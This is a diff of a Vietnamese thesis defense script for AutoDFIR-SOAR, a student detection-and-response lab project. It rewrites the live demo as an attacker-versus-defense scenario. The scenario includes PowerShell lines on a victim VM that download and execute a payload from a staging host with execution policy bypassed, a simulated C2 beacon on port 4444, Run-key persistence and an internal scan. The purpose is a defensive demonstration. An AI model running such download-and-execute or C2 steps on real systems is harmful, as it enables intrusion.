@@ -70,25 +70,23 @@ Tài liệu này cung cấp bộ khung trình bày bảo vệ đồ án **Projec
 
 ---
 
-## 4. Kịch bản Live Demo End-to-End (8–10 phút)
+## 4. Kịch bản Live Demo Thực chiến: Attacker vs. Hàng rào Phòng thủ (8–10 phút)
 
-### 4.1. Chuẩn bị trước Giờ Demo
+Kịch bản này mô phỏng song song hai góc nhìn thực tế: **Attacker Staging + C2 Beacon** ([demo_c2_sim.py](scripts/demo_c2_sim.py)) đối chiếu trực tiếp với **Hàng rào Phòng thủ AutoDFIR-SOAR** (pfSense ACL -> Suricata SPAN -> Wazuh `100300` -> Cô lập chọn lọc cắt đứt C2 -> Live DFIR `SHA-256 VERIFIED` -> YARA -> Telegram). Kịch bản **không** dùng `AUTODFIR_SMOKE_TEST_MARKER_2026`.
 
-- Khởi động `pfSense-FW` và `Ubuntu-Wazuh-SOC` ở chế độ Headless (`Start without GUI`), khởi động `WIN10-VICTIM` ở trạng thái sạch.
-- **Trên Windows Host:** Khởi chạy HTTP Staging Server phục vụ `stage.ps1` tại `127.0.0.1:8080`:
+### 4.1. Bố trí 4 Cửa sổ & Chuẩn bị trước Giờ Demo
+
+Khởi động 3 VM từ bộ snapshot sạch đã đồng bộ: `pfSense-FW` (`pfSense_m4_VLAN_SPAN_Ready`, Headless), `Ubuntu-Wazuh-SOC` (`Wazuh_M5_final_ready`, Headless) và `WIN10-VICTIM` (`Win10_M5_Final_Ready`).
+
+1. **Cửa sổ 1 — Attacker Console trên `[Máy Host - Windows]`** (chạy tại `D:\AutoDFIR-SOAR`):
 
 ```powershell
-$stageDir = Join-Path $env:TEMP "autodfir_m5_stage"
-New-Item -ItemType Directory -Path $stageDir -Force | Out-Null
-@'
-$AutoDfirMarker = "AUTODFIR_SMOKE_TEST_MARKER_2026"
-Write-Output "Staging payload executed in PID $PID"
-Start-Sleep -Seconds 35
-'@ | Set-Content -Path (Join-Path $stageDir "stage.ps1") -Encoding ASCII
-python -m http.server 8080 --bind 127.0.0.1 --directory $stageDir
+python docs/scripts/demo_c2_sim.py
 ```
 
-- **Trên `Ubuntu-Wazuh-SOC` (SSH `socadmin@192.168.56.10`):** Xác nhận 5 dịch vụ, Agent `001` và DFIR Receiver:
+*(Tự động phục vụ payload vô hại `/payload.ps1` qua HTTP `127.0.0.1:8080` — nhìn từ VM là `10.0.2.2:8080` — đồng thời mở TCP C2 Listener tại cổng `4444` và cảnh báo mất nhịp beacon sau `7.0s`.)*
+
+2. **Cửa sổ 2 — SOC Live Monitor trên `[Máy ảo Ubuntu-Wazuh-SOC - SSH]`** (`ssh socadmin@192.168.56.10`):
 
 ```bash
 systemctl is-active wazuh-indexer wazuh-manager suricata dfir-receiver span-nic-setup
@@ -96,9 +94,20 @@ sudo /var/ossec/bin/agent_control -l
 curl -s http://192.168.56.10:8000/health | python3 -m json.tool
 ```
 
-### 4.2. Trình tự Biểu diễn Trực tiếp
+Sau khi xác nhận `5/5 active`, Agent `001 Active` và `"yara_status": "loaded"`, bật luồng giám sát cảnh báo trực tiếp:
 
-1. **Phần 1 (2 phút) — Xác minh Firewall ACL pfSense (`WIN10-VICTIM`):**
+```bash
+sudo tail -n 0 -F /var/ossec/logs/alerts/alerts.json | jq --unbuffered -R -r 'fromjson? | select(type=="object" and (.rule.id | test("^(1001|1002|1003|92041|92043|92052|92302)"))) | "\(.timestamp[11:19]) | L\(.rule.level) | R\(.rule.id) | A\(.agent.id) | \(.rule.description)"'
+```
+
+*(Tùy chọn mở thêm tab SSH chạy `sudo journalctl -u dfir-receiver -f -n 0` để quan sát bước xác thực `SHA-256` và quét YARA theo thời gian thực.)*
+
+3. **Cửa sổ 3 — Victim Endpoint trên `[Máy ảo WIN10-VICTIM - VirtualBox Console]`:** Mở sẵn PowerShell Administrator.
+4. **Cửa sổ 4 — Telegram Desktop / Mobile:** Mở sẵn khung chat nhận cảnh báo sự cố từ AutoDFIR Bot.
+
+### 4.2. Trình tự Biểu diễn Trực tiếp (4 Phần)
+
+1. **Phần 1 (1.5 phút) — Xác minh Hàng rào Phân tách Mạng pfSense ACL (`[Máy ảo WIN10-VICTIM - VirtualBox Console]`):**
 
 ```powershell
 Test-NetConnection 192.168.99.10 -Port 1514 | Select-Object RemotePort, TcpTestSucceeded
@@ -109,32 +118,60 @@ Test-NetConnection 192.168.99.10 -Port 443  | Select-Object RemotePort, TcpTestS
 
 *(Kỳ vọng: `1514`, `8000` trả `True`; `22`, `443` trả `False`.)*
 
-2. **Phần 2 (5 phút) — Cross-Correlation `100300` -> Selective Containment -> Live DFIR -> Telegram:**
-   - **Trên `WIN10-VICTIM`:** Thực thi chuỗi tải payload HTTP từ `10.0.2.2:8080` và kiểm tra cô lập sau `3–5 giây`:
+2. **Phần 2 (4 phút) — Attacker Tấn công Kill Chain 3 Bước & Hàng rào Tự động Cắt đứt C2 (`[Máy ảo WIN10-VICTIM - VirtualBox Console]`):**
 
 ```powershell
-powershell.exe -NoProfile -Command '$r = Invoke-WebRequest -Uri "http://10.0.2.2:8080/stage.ps1" -UseBasicParsing; $AutoDfirMarker = "AUTODFIR_SMOKE_TEST_MARKER_2026"; $s = "Start-BitsTransfer CurrentVersion\Run"; Write-Output "Correlated PID: $PID"; Start-Sleep -Seconds 35'
+Invoke-WebRequest -Uri http://10.0.2.2:8080/payload.ps1 -OutFile C:\DFIR_Staging\payload.ps1 -UseBasicParsing
+Start-Sleep -Seconds 3
+powershell.exe -NoProfile -ExecutionPolicy Bypass -Command 'Invoke-WebRequest -Uri http://10.0.2.2:8080/payload.ps1 -UseBasicParsing | Out-Null; & C:\DFIR_Staging\payload.ps1'
 ```
+
+Diễn biến đồng thời trên 4 cửa sổ:
+
+| Mốc Thời gian | Attacker Console (`Host`) | Victim Console (`WIN10-VICTIM`) | SOC Live Monitor (`Ubuntu`) | Telegram / DFIR Server |
+| :---: | :--- | :--- | :--- | :--- |
+| **`t = 0s`** | `[STAGE] GET /payload.ps1 -> 200 OK` | Bước 1 tải `payload.ps1` | `R100201` (`T1059.001`), `R100202` (`T1105`), `R100204` (`T1071.001`) | — |
+| **`t = ~3s`** | `[C2] [+] SESSION ACTIVE \| BEACON\|seq=1...` | `Beacon #1 -> C2 10.0.2.2:4444 CONNECTED`, chạy `reg add` & SYN scan nội bộ | `R100300` (`L12`, `A001`), `R92041`/`R92302` (`T1547.001`), `R100203` (`T1046`) | — |
+| **`t = ~4–5s`** | Không còn beacon mới | `Beacon #2 -> BLOCKED BY SELECTIVE CONTAINMENT` | `R92052` (AR trigger), `3x R92043` (`netsh` firewall rules) | — |
+| **`t = ~10s`** | `[C2] [!] HEARTBEAT LOST (>7.0s) -- C2 CHANNEL SEVERED BY DEFENSE BARRIER` | Các beacon tiếp theo tiếp tục bị chặn | — | `procdump64` hoàn tất thu thập RAM |
+| **`t = ~23–28s`** | Phiên C2 hoàn toàn đứt kết nối | Hoàn tất `payload.ps1` | — | Báo cáo `SHA-256 VERIFIED`, YARA khớp `AutoDFIR_PowerShell_Obfuscation_Memory` & `AutoDFIR_LOLBin_Staging_Memory` (không có marker) |
+
+3. **Phần 3 (1.5 phút) — Kiểm chứng Cô lập Chọn lọc & Hồ sơ Pháp chứng:**
+   - Trên **`[Máy ảo WIN10-VICTIM - VirtualBox Console]`**:
 
 ```powershell
 ping 8.8.8.8 -n 2
 Test-NetConnection 192.168.99.10 -Port 8000 | Select-Object RemotePort, TcpTestSucceeded
 ```
 
-   - **Trên `Ubuntu-Wazuh-SOC`:** Đối chiếu cảnh báo `100300`, gói chứng cứ tại `/var/dfir_evidence/` và báo cáo Telegram:
+   *(Kỳ vọng: `ping 8.8.8.8` báo `General failure`, nhưng kênh chứng cứ `192.168.99.10:8000` vẫn `True`.)*
+
+   - Trên **`[Máy ảo Ubuntu-Wazuh-SOC - SSH]`** (dừng tail bằng `Ctrl+C` rồi xem case mới nhất):
 
 ```bash
-sudo grep -a '"id":"100300"' /var/ossec/logs/alerts/alerts.json | tail -n 1 | jq '{ts: .timestamp, rule: .rule.id, lvl: .rule.level, desc: .rule.description}'
-ls -lt /var/dfir_evidence/ | head -n 3
+LATEST=$(ls -td /var/dfir_evidence/Case_* | head -n 1)
+cat "$LATEST/custody_metadata.json"
+cat "$LATEST/extracted/triage_summary.txt"
 ```
 
-3. **Phần 3 (1 phút) — Khôi phục Mạng (`WIN10-VICTIM`):**
+4. **Phần 4 (1 phút) — Khôi phục Mạng & Dọn dẹp:**
+   - Trên **`[Máy ảo WIN10-VICTIM - VirtualBox Console]`**:
 
 ```powershell
 powershell.exe -ExecutionPolicy Bypass -File C:\DFIR_Tools\dfir-unisolate.ps1
+Remove-Item C:\DFIR_Staging\payload.ps1 -Force -ErrorAction SilentlyContinue
 ping 8.8.8.8 -n 2
 ```
 
-### 4.3. Phương án Dự phòng
+   - Trên **`[Máy Host - Windows]`**: nhấn `Ctrl+C` tại cửa sổ `demo_c2_sim.py`.
 
-Nếu môi trường trình chiếu không đủ tài nguyên chạy đồng thời 3 VM, trình bày trực tiếp bộ 4 sơ đồ tại [docs/diagrams/README.md](diagrams/README.md), chạy phân tích trên bộ bằng chứng đã lưu bằng `python docs/scripts/eval_metrics.py`, và trình chiếu bản ghi màn hình đã chuẩn bị sẵn.
+### 4.3. Phương án Dự phòng & 4 Ảnh chụp Quan trọng cho Báo cáo / Slide
+
+Nếu môi trường trình chiếu không đủ tài nguyên chạy đồng thời 3 VM, trình bày trực tiếp bộ 4 sơ đồ tại [docs/diagrams/README.md](diagrams/README.md), chạy `python docs/scripts/eval_metrics.py --evidence-dir evidence/evaluation` và phát video Demo dự phòng đã quay trước.
+
+Khi quay video diễn tập, chụp lại 4 khung hình trọng tâm để nhúng vào Chương 5 báo cáo và Slide 12:
+
+1. **Góc nhìn Attacker (`demo_c2_sim.py`):** Dòng `SESSION ACTIVE | BEACON|seq=1` chuyển sang `HEARTBEAT LOST (>7.0s)`.
+2. **Góc nhìn SOC Live Monitor (`alerts.json`):** Chuỗi `100201`/`100202`/`100204` hội tụ lên `100300` (`L12`), kèm `92052` và `3x 92043`.
+3. **Hồ sơ Pháp chứng (`custody_metadata.json`):** Trạng thái `SHA-256 VERIFIED` và 2 luật YARA hành vi khớp trên `proc_<PID>.dmp` (không có marker).
+4. **Cảnh báo & Cô lập Chọn lọc:** Tin nhắn Telegram thực tế kèm màn hình Victim (`ping 8.8.8.8` rớt, `192.168.99.10:8000` `True`).
